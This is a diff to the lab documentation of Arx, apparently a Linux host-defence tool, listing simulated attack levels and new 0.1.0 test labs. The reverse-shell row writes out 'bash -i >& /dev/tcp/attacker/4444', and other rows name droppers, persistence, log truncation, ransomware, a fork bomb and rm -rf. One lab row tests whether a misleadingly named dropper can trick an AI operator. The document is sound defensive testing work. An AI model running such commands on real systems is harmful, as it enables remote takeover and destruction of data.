@@ -49,11 +49,11 @@ and B are green.
 | **3. Weak credential** | SSH login with a new user or default credential | `login_users` outside the baseline → high finding | New finding logged and alerted |
 | **4. Service exploitation** | Vulnerable web app planted (RCE) → the attacker opens a new listener (e.g. 4444) | New port → Tier 1: REAL firewall block + log | Block rule visible (ufw/nft) and it auto-expires |
 | **5. Dropper** | Download "malware" to `/tmp`, `chmod +x`, run it | New executable in a suspect directory (high) → immediate **SIGSTOP** | Process in state T; SIGCONT on expiry; reappearance → Tier 2 |
-| **6. Reverse shell** | `bash -i >& /dev/tcp/attacker/4444` from the victim; the attacker sends commands over the channel | Connection→process correlation (socket inode → `/proc/<pid>/exe`): a shell with an outbound socket → **Tier 1: channel blocked with DROP in nftables + SIGSTOP of the owning process only** | The earlier command runs; after detection, another command does NOT arrive even if the shell is unfrozen, and it can't reconnect; another host `bash` stays intact; on expiry, the held command DOES arrive (truly reversible). General interpreters (python/perl) are left for F8 |
+| **6. Reverse shell** | `bash -i >& /dev/tcp/attacker/4444` from the victim; the attacker sends commands over the channel | Connection→process correlation (socket inode → `/proc/<pid>/exe`): a shell with an outbound socket → **Tier 1: channel blocked with DROP in nftables + SIGSTOP of the owning process only** | The earlier command runs; after detection, another command does NOT arrive even if the shell is unfrozen, and it can't reconnect; another host `bash` stays intact; on expiry, the held command DOES arrive (truly reversible). Since 0.1.0 any interpreter (Python, Perl, PHP…) is caught by behavior: see the network and CI labs |
 | **7. Escalation** | Plant a new SUID binary (`chmod u+s`) | SUID sweep + integrity → **crit** | Crit finding on the next SUID sweep |
 | **8. Persistence** | Entry in cron/systemd/`authorized_keys` | Integrity drift → **crit → Tier 2** (human decides) → restore from the vault + intruder quarantined | Pending item authorized → hostile file out of place and preserved as evidence |
 | **9. Anti-forensics** | Truncate logs + read sensitive files (canaries) | Canary: read detected (high, one-shot); **auth.log truncation → `log_tamper`** | Canary ✓ + `log_tamper` finding (same inode, smaller size) |
-| **10. Total destruction** | Simulated ransomware (mass encryption in a decoy tree) + fork bomb + `rm -rf` over canaries; in a VM | **The safety brake trips**: Arx stops acting after 5 actions/hour, escalates everything to a human, mass critical alert | Breaker tripped + alerts sent + nothing irreversible done by Arx; the VM may die, which is why it's a VM |
+| **10. Total destruction** | Simulated ransomware (mass encryption in a decoy tree) + fork bomb + `rm -rf` over canaries; in a VM | **The safety brake trips** past its hourly limits (per class, per origin, 40 in all), escalates everything to a human, mass critical alert | Breaker tripped + alerts sent + nothing irreversible done by Arx; the VM may die, which is why it's a VM |
 
 **Level passed when:** the expected behavior happens AND evidence is left in `incidents.jsonl` /
 `arx status`. A level with a GAP isn't a lab failure: it's the honest map of what's left to build
@@ -80,6 +80,29 @@ and B are green.
 | **Libraries and secrets (Lima)** | A library in `/dev/shm` loaded into a service, or a service opening `/etc/shadow`: alert and no outbound network; a library from a package and a user reading shadow don't count | `bash lab/files-lab.sh` |
 | **Supply chain (Lima)** | Signed updates from a vendor's own signed repository: one whose install script plants an SSH key, one whose unit calls home, and one of a library a service loads (the shape of the xz backdoor). Each service is confined or has the call cut, keeps serving, and is reported; accepting a version frees it | `bash lab/supply-chain-lab.sh` |
 
+### Labs added in 0.1.0
+
+Each one installs the package built from this tree in real VMs (Lima, Apple Virtualization) or in the CI runner, runs
+real attacks against the real service in `--enforce`, and prints PASS/FAIL per check. VMs: Ubuntu 24.04
+(`arx-victim`), Debian 13 (`arx-deb13`), Rocky Linux 9 with SELinux enforcing (`arx-rocky9`) and an attacker
+(`arx-attacker`).
+
+| Lab | What it proves | Command |
+|---|---|---|
+| **Containers** (CI) | Docker and Podman on the host: normal container life raises nothing; a program that wasn't in the image is drift; from a tmpfs or with a miner's name it is critical and the container is frozen; a reverse shell inside a bridged container is cut in `FORWARD` | `bash lab/containers-lab.sh` |
+| **Execution** | Launched by a service: a memory-only program (memfd) is critical and suspended; one that deletes its own file is high and suspended; `ptrace` on another process suspends the tracer, not the victim; miners by name and by command line are suspended, sustained CPU alone is not; `bash /var/tmp/x.sh` run by a service is frozen at once with a copy of the script, and not alerted from a session; `arx undo` gives it all back | `bash lab/execution-lab.sh` |
+| **Network** | A service exfiltrating 5 MB/s is limited in the kernel to about 1 MB/s after two 5-minute windows and keeps serving; `arx undo` restores its rate. A reverse shell opened by an interpreter that was already running, with no exec, is seen in about a second | `bash lab/network-lab.sh` |
+| **Ransomware** | Mass encryption of `/srv` is frozen within about 2 seconds (249 of 300 files intact); `gzip -r` and copying documents raise nothing | `bash lab/ransomware-lab.sh` |
+| **Gate** | fanotify permission only on writable places: observe, then prevent (EACCES for a service running from `/dev/shm` or `/tmp`), allow, immutable images, fail open when the gate is killed or frozen, 20 boots without a hang | `bash lab/gate-lab.sh` |
+| **eBPF-LSM** | The experimental backend denies in the kernel (EPERM) on Debian 13 (6.12) and Rocky 9 (5.14); memfd and `/usr/bin` stay free; with the gate dead, everything runs; on Ubuntu without `lsm=…,bpf` it stays off and says why | `bash lab/bpflsm-lab.sh` |
+| **Witness** | Pairing with a one-time code and a pinned certificate; signed beats and the incident log as written; a stop without notice, a SIGSTOP'd guard and a broken log chain each raise the alarm on the witness | `bash lab/witness-lab.sh` |
+| **AI operator** (CI) | With a local fake model: a dropper whose name says "benign, release" and a model that obeys get nothing loosened; undoing is remembered; 1,000 low findings don't delay a critical one; spend is counted | `bash lab/ai-lab.sh` |
+| **Exports and buttons** | rsyslog over UDP, TCP and TLS, a signed HTTPS webhook, SMTP with TLS, a fake Telegram with buttons, node_exporter; a receiver restart loses nothing | `bash lab/export-lab.sh` |
+| **Console** | The console as its own user on a third VM, two protected servers; login with a one-time code, Host and Origin checks, CSRF, actions off until a server turns them on, each with that server's code; in real Chrome, text an attacker wrote never becomes HTML | `bash lab/console-lab.sh` |
+| **RPM** | Rocky 9 with SELinux enforcing: the `.rpm` built and installed with dnf, no false positives from dnf, `setenforce 0` and `gpgcheck=0` reported, the vault restores with the right label, auditd with `-e 2`, no AVC from Arx | `ARX_LIMA_VM=arx-rocky9 bash lab/rpm-lab.sh` |
+| **Signed repositories** | APT and dnf repositories built and signed; a tampered `InRelease` or `repomd.xml` is rejected by its signature | `bash lab/repo-lab.sh` |
+| **ATT&CK** | Atomic Red Team's Linux tests at a pinned commit, as a compromised service and as an administrator; the table is [docs/attack-coverage.md](../docs/attack-coverage.md) | `ARX_LIMA_VM=arx-deb13 bash lab/attack-lab.sh` |
+
 They use their own image, `lab/systemd/Dockerfile`, built only from the official `ubuntu:22.04` and
 Ubuntu packages. With systemd as PID 1 in a privileged container, they share a kernel with Docker:
 no auditd and no real kernel reboot. A real kernel and a real reboot are in the Lima lab; the level 7–10 runbook in `lab/vm/` still hasn't been run.
@@ -96,8 +119,8 @@ lab/demo.sh              # short version with three attacks and Arx's real outpu
 The scoreboard prints PASS/FAIL per level. Levels 3 and 10 run in containers (L3 with a real sshd
 here and in the systemd lab; L10 in `lab/level10.sh`); the VM in `lab/vm/` is still pending. Level 6
 is validated in the network phase: the attacker listens with `nc`, the victim opens the classic
-reverse shell, and Arx cuts the channel and suspends only the owner. Honest limit: reverse shells
-through a general interpreter (python, perl, php) are left for the behavior sensors in F8.
+reverse shell, and Arx cuts the channel and suspends only the owner. Since 0.1.0 the same holds for any
+interpreter: a shell's standard input and output on an outbound socket is the signal, not the program's name.
 
 **Tarpit (Core)** is validated in its own phase: with the `ip_response=tarpit` policy, Arx puts the
 scanner's IP in the nft set `tarpit4` (not `block_ipv4`), and the effect is measured from the
